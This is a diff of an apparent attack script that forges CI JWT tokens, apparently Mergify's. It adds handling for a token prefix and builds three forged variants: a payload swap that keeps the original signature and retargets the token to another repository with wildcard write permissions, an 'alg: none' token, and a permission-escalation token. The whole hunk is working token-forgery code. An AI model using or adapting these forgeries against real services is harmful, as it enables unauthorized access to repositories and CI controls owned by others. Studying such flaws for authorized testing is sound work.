@@ -41,15 +41,17 @@ const paths = [
   `/orgs/${own}/role-grants/me`,
 ];
 // CI-token forgery: Mergify signs this JWT itself; retarget it to a sibling repo of the SAME owner (ar-bpvp).
-const [h64, p64, s64] = exBody.token.split(".");
+const pre = exBody.token.slice(0, exBody.token.indexOf("eyJ"));
+const [h64, p64, s64] = exBody.token.slice(pre.length).split(".");
+console.log("CI TOKEN PREFIX", JSON.stringify(pre));
 const hdr = JSON.parse(Buffer.from(h64, "base64url"));
 console.log("CI TOKEN HEADER", JSON.stringify(hdr));
 const b = (o) => Buffer.from(JSON.stringify(o)).toString("base64url");
 const swapped = { ...ci, repository_id: Number(process.env.OTHER_REPO_ID || 1440884463), permissions: { "*": "write" } };
 const forged = {
-  "payload-swap-keep-sig": `${h64}.${b(swapped)}.${s64}`,
-  "alg-none": `${b({ ...hdr, alg: "none" })}.${b(swapped)}.`,
-  "perm-escalate-own-repo-keep-sig": `${h64}.${b({ ...ci, permissions: { ci_reporting: "write", quarantines: "write", merge_queue: "read" } })}.${s64}`,
+  "payload-swap-keep-sig": `${pre}${h64}.${b(swapped)}.${s64}`,
+  "alg-none": `${pre}${b({ ...hdr, alg: "none" })}.${b(swapped)}.`,
+  "perm-escalate-own-repo-keep-sig": `${pre}${h64}.${b({ ...ci, permissions: { ci_reporting: "write", quarantines: "write", merge_queue: "read" } })}.${s64}`,
 };
 for (const [n, t] of Object.entries(forged)) {
   mask(t);
